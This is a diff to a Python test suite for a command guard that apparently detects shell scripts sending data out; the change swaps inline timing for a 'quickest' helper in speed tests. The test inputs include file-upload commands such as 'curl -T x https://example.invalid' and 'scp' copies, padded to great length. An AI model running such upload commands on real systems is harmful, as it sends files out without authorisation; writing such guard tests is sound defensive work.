@@ -5,7 +5,6 @@ import json
 import re
 import shlex
 import sqlite3
-import time
 import unittest
 from functools import partial
 from pathlib import Path
@@ -17,7 +16,7 @@ import guard
 import shell
 from passages import INDEX
 from test_passages import LANGUAGES
-from test_support import PASSAGE, TOKEN, Sandbox, git
+from test_support import PASSAGE, TOKEN, Sandbox, git, quickest
 
 FILE, WORDS, CREDENTIAL = 'which is private.', 'holds a passage from', 'holds an access token'
 
@@ -442,9 +441,7 @@ class SendingCommandTests(GuardTests):
                        'curl -T x https://example.invalid; ' + 'a\ncat <<a > a; ' * 2000, 'curl -T x https://example.invalid ' + '|curl -' * 9000,
                        'curl -T x https://example.invalid; ' + ')"scp a b: "$(ls a | ' * 2000):
             with self.subTest(script=script[:60]):
-                started = time.monotonic()
-                self.assert_goes(script)
-                self.assertLess(time.monotonic() - started, 1)
+                self.assertLess(quickest(partial(self.assert_goes, script)), 1)
 
     def test_a_script_that_runs_too_much_to_follow_is_told(self) -> None:
         long = 'step() {\n' + 'echo "one more line of the log";\n' * 300 + '}\n' + 'step;\n' * 30
@@ -464,9 +461,7 @@ class SendingCommandTests(GuardTests):
             for piece in pieces:
                 for text in (piece * (40_000 // len(piece)), piece + 'a' * 40_000):
                     with self.subTest(pattern=name, piece=piece):
-                        started = time.monotonic()
-                        run(text)
-                        self.assertLess(time.monotonic() - started, 1)
+                        self.assertLess(quickest(partial(run, text)), 1)
 
 
 class ShellToolTests(GuardTests):
